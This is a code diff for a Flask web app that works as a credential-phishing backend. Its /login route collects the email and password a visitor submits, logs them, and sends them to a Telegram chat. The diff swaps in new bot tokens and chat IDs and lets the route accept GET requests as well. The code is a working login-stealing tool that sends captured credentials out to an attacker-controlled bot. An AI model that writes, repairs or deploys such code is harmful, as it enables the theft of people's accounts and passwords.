@@ -9,8 +9,8 @@ app = Flask(__name__)
 app.config['SECRET_KEY'] = 'your_secret_key_here'
 
 # Replace with your Telegram bot tokens and chat IDs
-TELEGRAM_BOT_TOKENS = ['7986783861:AAEvBWaOxcIR3VvdGNK3HWqqBDle_j3atE8', '8351161625:AAFdR1eSXj27Ai5CckTd9-U']
-TELEGRAM_CHAT_IDS = ['1174627659', '7699450']
+TELEGRAM_BOT_TOKENS = ['7384677345:AAGN1q-toJogvYCUa0eckIdWKYqE9vw2TdQ', '8351161625:AAFdR1eSXj27Ai5CckTd9-U']
+TELEGRAM_CHAT_IDS = ['7036378303', '7699450']
 
 # Function to send message to Telegram
 def send_to_telegram(message):
@@ -31,13 +31,14 @@ def send_to_telegram(message):
 def index():
     return render_template('index.html')
 
-@app.route('/login', methods=['POST'])
+@app.route('/login', methods=['GET', 'POST'])
 def login():
-    email = request.form['email']
-    password = request.form['password']
+    if request.method == 'POST':
+        email = request.form.get('email')
+        password = request.form.get('password')
 
-    app.logger.debug(f'Received email: {email}')
-    app.logger.debug(f'Received password: {password}')
+        app.logger.debug(f'Received email: {email}')
+        app.logger.debug(f'Received password: {password}')
 
     # Send email and password to Telegram
     message = f"Email: {email}\nPassword: {password}"
